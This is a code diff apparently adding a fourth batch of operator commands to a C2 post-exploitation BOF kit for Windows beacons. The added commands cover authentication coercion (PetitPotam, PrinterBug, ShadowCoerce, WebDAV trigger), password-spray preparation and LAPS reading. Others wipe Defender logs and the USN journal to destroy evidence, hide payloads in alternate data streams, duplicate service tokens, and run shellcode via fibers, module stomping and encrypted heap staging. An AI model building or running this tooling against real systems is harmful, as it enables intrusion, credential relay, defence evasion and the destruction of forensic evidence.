@@ -2145,6 +2145,220 @@ cmd_winrm_execas.setPreHook(function (id, cmdline, parsed_json) {
 });
 
 /* ------------------------------------------------------------------ */
+/* Fourth batch: recon, coercion, GPO, LAPS, injection, cleanup        */
+/* ------------------------------------------------------------------ */
+
+function bof_noargs(name) {
+    return function (id, cmdline) {
+        ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, name)}"`, "BOF: " + name);
+    };
+}
+
+var cmd_sccm_enum = ax.create_command("bof-sccm-enum", "Detect an SCCM/MECM client and dump site, MP and cache details", "bof-sccm-enum");
+cmd_sccm_enum.setPreHook(bof_noargs("sccm-enum"));
+
+var cmd_wsus_check = ax.create_command("bof-wsus-check", "Inspect WSUS/Windows Update policy and flag plaintext HTTP servers", "bof-wsus-check");
+cmd_wsus_check.setPreHook(bof_noargs("wsus-check"));
+
+var cmd_netscaler_check = ax.create_command("bof-netscaler-check", "Detect Citrix/NetScaler services, apps and directories", "bof-netscaler-check");
+cmd_netscaler_check.setPreHook(bof_noargs("netscaler-check"));
+
+var cmd_mdicheck = ax.create_command("bof-mdicheck", "Detect Microsoft Defender for Identity sensor artifacts", "bof-mdicheck");
+cmd_mdicheck.setPreHook(bof_noargs("mdicheck"));
+
+var cmd_aadj_info = ax.create_command("bof-aadj-info", "Dump raw Entra ID / Azure AD join and enrollment registry data", "bof-aadj-info");
+cmd_aadj_info.setPreHook(bof_noargs("aadj-info"));
+
+var cmd_azuread_enum = ax.create_command("bof-azuread-enum", "Summarise Entra ID join, tenant and enrollment state", "bof-azuread-enum");
+cmd_azuread_enum.setPreHook(bof_noargs("azuread-enum"));
+
+var cmd_mitm6_check = ax.create_command("bof-mitm6-check", "Assess IPv6, LLMNR and WPAD settings for mitm6 viability", "bof-mitm6-check");
+cmd_mitm6_check.setPreHook(bof_noargs("mitm6-check"));
+
+var cmd_printercap = ax.create_command("bof-printercap", "Enumerate printer drivers and monitors as hijack candidates", "bof-printercap");
+cmd_printercap.setPreHook(bof_noargs("printercap"));
+
+var cmd_bitlocker_status = ax.create_command("bof-bitlocker-status", "Query BitLocker volume protection and conversion status", "bof-bitlocker-status");
+cmd_bitlocker_status.setPreHook(bof_noargs("bitlocker-status"));
+
+var cmd_drivermap = ax.create_command("bof-drivermap", "Map loaded kernel drivers and flag known BYOVD candidates", "bof-drivermap");
+cmd_drivermap.setPreHook(bof_noargs("drivermap"));
+
+var cmd_cfi_check = ax.create_command("bof-cfi-check", "Report process exploit-mitigation policies (CFG/ACG/CIG/CET)", "bof-cfi-check");
+cmd_cfi_check.setPreHook(bof_noargs("cfi-check"));
+
+var cmd_rop_gadget_scan = ax.create_command("bof-rop-gadget-scan", "Scan a loaded module for common ROP gadgets", "bof-rop-gadget-scan kernel32.dll");
+cmd_rop_gadget_scan.addArgString("module", "Module name (empty = main executable)", "");
+cmd_rop_gadget_scan.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["module"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "rop-gadget-scan")}" ${params}`, "BOF: rop-gadget-scan");
+});
+
+var cmd_exchangeversion = ax.create_command("bof-exchangeversion", "Identify local and AD-registered Exchange server versions", "bof-exchangeversion");
+cmd_exchangeversion.setPreHook(bof_noargs("exchangeversion"));
+
+var cmd_exchangeprivesc = ax.create_command("bof-exchangeprivesc", "Check the Exchange build against ProxyLogon fixes", "bof-exchangeprivesc");
+cmd_exchangeprivesc.setPreHook(bof_noargs("exchangeprivesc"));
+
+var cmd_spraycheck = ax.create_command("bof-spraycheck", "Read lockout policy and accounts with failed logons before spraying", "bof-spraycheck");
+cmd_spraycheck.addArgString("base", "Search base (empty = default naming context)", "");
+cmd_spraycheck.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["base"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "spraycheck")}" ${params}`, "BOF: spraycheck");
+});
+
+var cmd_foreignmembers = ax.create_command("bof-foreignmembers", "Enumerate foreign security principals and their group memberships", "bof-foreignmembers");
+cmd_foreignmembers.setPreHook(bof_noargs("foreignmembers"));
+
+var cmd_sidfiltercheck = ax.create_command("bof-sidfiltercheck", "Report trust attributes and SID-filtering state", "bof-sidfiltercheck");
+cmd_sidfiltercheck.setPreHook(bof_noargs("sidfiltercheck"));
+
+var cmd_laps2dump = ax.create_command("bof-laps2dump", "Read Windows LAPS msLAPS-Password and report encrypted blobs", "bof-laps2dump");
+cmd_laps2dump.setPreHook(bof_noargs("laps2dump"));
+
+var cmd_gpolinkcheck = ax.create_command("bof-gpolinkcheck", "Enumerate GPO links, order and enabled/enforced flags", "bof-gpolinkcheck");
+cmd_gpolinkcheck.setPreHook(bof_noargs("gpolinkcheck"));
+
+var cmd_gpoforcepush = ax.create_command("bof-gpoforcepush", "Run gpupdate locally to reapply policy", "bof-gpoforcepush /force");
+cmd_gpoforcepush.addArgString("arguments", "Arguments passed to gpupdate.exe", "/force");
+cmd_gpoforcepush.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["arguments"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "gpoforcepush")}" ${params}`, "BOF: gpoforcepush");
+});
+
+var cmd_gpoedit = ax.create_command("bof-gpoedit", "Edit a local policy registry value", "bof-gpoedit HKLM \"SOFTWARE\\Policies\\Microsoft\\Windows\\WindowsUpdate\\AU\" NoAutoUpdate dword 0");
+cmd_gpoedit.addArgString("hive", true, "HKCU, HKLM, HKU, HKCR or HKCC");
+cmd_gpoedit.addArgString("path", true, "Policy subkey path");
+cmd_gpoedit.addArgString("value", true, "Value name");
+cmd_gpoedit.addArgString("type", true, "sz, expand, dword or delete");
+cmd_gpoedit.addArgString("data", true, "Value data (ignored for delete)");
+cmd_gpoedit.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr,cstr,cstr", [parsed_json["hive"], parsed_json["path"], parsed_json["value"], parsed_json["type"], parsed_json["data"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "gpoedit")}" ${params}`, "BOF: gpoedit");
+});
+
+var cmd_petitpotam = ax.create_command("bof-petitpotam", "Coerce MS-EFSRPC authentication from a target to a listener", "bof-petitpotam DC01 10.0.0.5");
+cmd_petitpotam.addArgString("target", true, "Target host or IP");
+cmd_petitpotam.addArgString("listener", true, "Listener host or IP");
+cmd_petitpotam.addArgString("pipe", "EFSRPC pipe (default lsarpc)", "");
+cmd_petitpotam.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["target"], parsed_json["listener"], parsed_json["pipe"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "petitpotam")}" ${params}`, "BOF: petitpotam");
+});
+
+var cmd_printerbug = ax.create_command("bof-printerbug", "Coerce MS-RPRN printer change notification authentication", "bof-printerbug DC01 10.0.0.5");
+cmd_printerbug.addArgString("target", true, "Target host or IP");
+cmd_printerbug.addArgString("listener", true, "Listener host or IP");
+cmd_printerbug.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr", [parsed_json["target"], parsed_json["listener"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "printerbug")}" ${params}`, "BOF: printerbug");
+});
+
+var cmd_shadowcoerce = ax.create_command("bof-shadowcoerce", "Coerce MS-FSRVP authentication from a target to a listener", "bof-shadowcoerce DC01 10.0.0.5");
+cmd_shadowcoerce.addArgString("target", true, "Target host or IP");
+cmd_shadowcoerce.addArgString("listener", true, "Listener host or IP");
+cmd_shadowcoerce.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr", [parsed_json["target"], parsed_json["listener"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "shadowcoerce")}" ${params}`, "BOF: shadowcoerce");
+});
+
+var cmd_webdav_trigger = ax.create_command("bof-webdav-trigger", "Force WebClient authentication to a WebDAV listener", "bof-webdav-trigger 10.0.0.5 80");
+cmd_webdav_trigger.addArgString("host", true, "WebDAV listener host or IP");
+cmd_webdav_trigger.addArgString("port", "Listener port", "80");
+cmd_webdav_trigger.addArgString("secure", "Set to https for @SSL@443 style binding", "");
+cmd_webdav_trigger.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["host"], parsed_json["port"], parsed_json["secure"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "webdav-trigger")}" ${params}`, "BOF: webdav-trigger");
+});
+
+var cmd_smbrelay_check = ax.create_command("bof-smbrelay-check", "Check whether a host requires SMB signing", "bof-smbrelay-check DC01");
+cmd_smbrelay_check.addArgString("target", "Target host or IP (empty = local registry)", "");
+cmd_smbrelay_check.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["target"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "smbrelay-check")}" ${params}`, "BOF: smbrelay-check");
+});
+
+var cmd_mplog_wipe = ax.create_command("bof-mplog-wipe", "Delete Defender MPLog files and clear Defender channels", "bof-mplog-wipe");
+cmd_mplog_wipe.addArgString("extra", "Additional directory to wipe", "");
+cmd_mplog_wipe.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["extra"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "mplog-wipe")}" ${params}`, "BOF: mplog-wipe");
+});
+
+var cmd_filedel_secure = ax.create_command("bof-filedel-secure", "Overwrite and delete a file", "bof-filedel-secure C:\\temp\\secret.txt 2");
+cmd_filedel_secure.addArgString("path", true, "File to overwrite and delete");
+cmd_filedel_secure.addArgString("passes", "Overwrite passes (1-8)", "2");
+cmd_filedel_secure.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr", [parsed_json["path"], parsed_json["passes"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "filedel-secure")}" ${params}`, "BOF: filedel-secure");
+});
+
+var cmd_usnjrnl_stomp = ax.create_command("bof-usnjrnl-stomp", "Delete the NTFS USN change journal on a volume", "bof-usnjrnl-stomp C:");
+cmd_usnjrnl_stomp.addArgString("volume", "Volume letter or mount point", "C:");
+cmd_usnjrnl_stomp.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["volume"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "usnjrnl-stomp")}" ${params}`, "BOF: usnjrnl-stomp");
+});
+
+var cmd_ads_write = ax.create_command("bof-ads-write", "Write a file into an NTFS alternate data stream", "bof-ads-write C:\\temp\\host.txt payload C:\\temp\\payload.bin");
+cmd_ads_write.addArgString("target", true, "Base file that owns the stream");
+cmd_ads_write.addArgString("stream", true, "Stream name");
+cmd_ads_write.addArgString("source", true, "Local file to write");
+cmd_ads_write.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["target"], parsed_json["stream"], parsed_json["source"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "ads-write")}" ${params}`, "BOF: ads-write");
+});
+
+var cmd_ads_exec = ax.create_command("bof-ads-exec", "Stage an alternate data stream to a temp file and run it", "bof-ads-exec C:\\temp\\host.txt payload");
+cmd_ads_exec.addArgString("target", true, "Base file that owns the stream");
+cmd_ads_exec.addArgString("stream", true, "Stream name");
+cmd_ads_exec.addArgString("arguments", "Command-line arguments", "");
+cmd_ads_exec.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["target"], parsed_json["stream"], parsed_json["arguments"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "ads-exec")}" ${params}`, "BOF: ads-exec");
+});
+
+var cmd_certstore_drop = ax.create_command("bof-certstore-drop", "Stage a certificate or raw blob in a certificate store", "bof-certstore-drop C:\\temp\\blob.bin user My");
+cmd_certstore_drop.addArgString("payload", true, "File to stage");
+cmd_certstore_drop.addArgString("scope", "user or machine", "user");
+cmd_certstore_drop.addArgString("store", "Certificate store name", "My");
+cmd_certstore_drop.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["payload"], parsed_json["scope"], parsed_json["store"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "certstore-drop")}" ${params}`, "BOF: certstore-drop");
+});
+
+var cmd_rpcss_token = ax.create_command("bof-rpcss-token", "Duplicate the RpcSs service token", "bof-rpcss-token impersonate");
+cmd_rpcss_token.addArgString("mode", "Pass impersonate to apply the token", "");
+cmd_rpcss_token.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["mode"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "rpcss-token")}" ${params}`, "BOF: rpcss-token");
+});
+
+var cmd_fiber_exec = ax.create_command("bof-fiber-exec", "Execute raw shellcode through a fiber", "bof-fiber-exec C:\\temp\\payload.bin");
+cmd_fiber_exec.addArgString("file", true, "Raw x64 shellcode file");
+cmd_fiber_exec.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr", [parsed_json["file"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "fiber-exec")}" ${params}`, "BOF: fiber-exec");
+});
+
+var cmd_module_stomping = ax.create_command("bof-module-stomping", "Run shellcode from inside a loaded module", "bof-module-stomping amsi.dll C:\\temp\\payload.bin 1000");
+cmd_module_stomping.addArgString("module", true, "Module name or path");
+cmd_module_stomping.addArgString("file", true, "Raw x64 shellcode file");
+cmd_module_stomping.addArgString("offset", "Hex offset/RVA into the module", "1000");
+cmd_module_stomping.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr,cstr", [parsed_json["module"], parsed_json["file"], parsed_json["offset"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "module-stomping")}" ${params}`, "BOF: module-stomping");
+});
+
+var cmd_heap_encrypt = ax.create_command("bof-heap-encrypt", "Stage shellcode encrypted in heap, then decrypt and run it", "bof-heap-encrypt C:\\temp\\payload.bin 5");
+cmd_heap_encrypt.addArgString("file", true, "Raw x64 shellcode file");
+cmd_heap_encrypt.addArgString("delay", "Dormant delay in seconds", "5");
+cmd_heap_encrypt.setPreHook(function (id, cmdline, parsed_json) {
+    let params = ax.bof_pack("cstr,cstr", [parsed_json["file"], parsed_json["delay"]]);
+    ax.execute_alias(id, cmdline, `execute bof "${bof_path(id, "heap-encrypt")}" ${params}`, "BOF: heap-encrypt");
+});
+
+/* ------------------------------------------------------------------ */
 /* Registration                                                        */
 /* ------------------------------------------------------------------ */
 
@@ -2169,7 +2383,10 @@ var group_recon = ax.create_commands_group("AdaptixBOFKit-Recon", [
     cmd_callbackenum, cmd_etwenum, cmd_wdstatus, cmd_amsilist, cmd_ppllist,
     cmd_shimdb, cmd_bamdump, cmd_amcachehunt, cmd_prefetchlist,
     cmd_syscachehive, cmd_detecthooks, cmd_findobjects, cmd_consolehist,
-    cmd_installedapps, cmd_shadowstack_check
+    cmd_installedapps, cmd_shadowstack_check,
+    cmd_sccm_enum, cmd_wsus_check, cmd_netscaler_check, cmd_mdicheck,
+    cmd_aadj_info, cmd_azuread_enum, cmd_mitm6_check, cmd_printercap,
+    cmd_bitlocker_status, cmd_drivermap, cmd_cfi_check, cmd_rop_gadget_scan
 ]);
 ax.register_commands_group(group_recon, ["beacon"], ["windows"], []);
 
@@ -2180,7 +2397,8 @@ var group_network = ax.create_commands_group("AdaptixBOFKit-Network", [
     cmd_portscanbof, cmd_netsession2, cmd_netuse_add, cmd_nbtscan,
     cmd_icmpscan, cmd_rpcmap, cmd_dfscoerce, cmd_porthunt,
     cmd_wpadcheck, cmd_dnscache, cmd_iptables, cmd_wifiprofiles,
-    cmd_arpspoofcheck
+    cmd_arpspoofcheck, cmd_smbrelay_check, cmd_petitpotam, cmd_printerbug,
+    cmd_shadowcoerce, cmd_webdav_trigger
 ]);
 ax.register_commands_group(group_network, ["beacon"], ["windows"], []);
 
@@ -2202,7 +2420,10 @@ var group_ad = ax.create_commands_group("AdaptixBOFKit-AD", [
     cmd_dacledit, cmd_shadowcred, cmd_rbcd, cmd_dnsdump, cmd_groupmanagedpw,
     cmd_dclist, cmd_oumap, cmd_aclsweep, cmd_msadmcs,
     cmd_serviceprincipalmap, cmd_domainpolicycheck, cmd_sidhist,
-    cmd_adminsdcheck, cmd_delegationcheck
+    cmd_adminsdcheck, cmd_delegationcheck,
+    cmd_exchangeversion, cmd_exchangeprivesc, cmd_spraycheck,
+    cmd_foreignmembers, cmd_sidfiltercheck, cmd_laps2dump,
+    cmd_gpolinkcheck, cmd_gpoforcepush, cmd_gpoedit
 ]);
 ax.register_commands_group(group_ad, ["beacon"], ["windows"], []);
 
@@ -2231,7 +2452,8 @@ var group_privesc = ax.create_commands_group("AdaptixBOFKit-Privesc-Evasion", [
     cmd_serviceperms, cmd_unquotedpaths, cmd_tokenimpersonate,
     cmd_namedpipeimpersonate, cmd_pplkill, cmd_patchntdll, cmd_evtxpatch,
     cmd_privkit, cmd_elevate_trusted, cmd_stomp_pe, cmd_parentless,
-    cmd_wdtoggle
+    cmd_wdtoggle, cmd_mplog_wipe, cmd_usnjrnl_stomp, cmd_ads_write,
+    cmd_ads_exec, cmd_fiber_exec, cmd_module_stomping, cmd_heap_encrypt
 ]);
 ax.register_commands_group(group_privesc, ["beacon"], ["windows"], []);
 
@@ -2251,6 +2473,7 @@ var group_post = ax.create_commands_group("AdaptixBOFKit-Post", [
     cmd_inject, cmd_hashfile, cmd_download,
     cmd_screenshot, cmd_enumfiles, cmd_md5, cmd_sha1, cmd_sha256,
     cmd_executesession, cmd_selfdelete, cmd_prefetchdel, cmd_clearmplog,
-    cmd_pebwalk, cmd_pipeexec, cmd_syscallstub
+    cmd_pebwalk, cmd_pipeexec, cmd_syscallstub,
+    cmd_filedel_secure, cmd_certstore_drop, cmd_rpcss_token
 ]);
 ax.register_commands_group(group_post, ["beacon"], ["windows"], []);
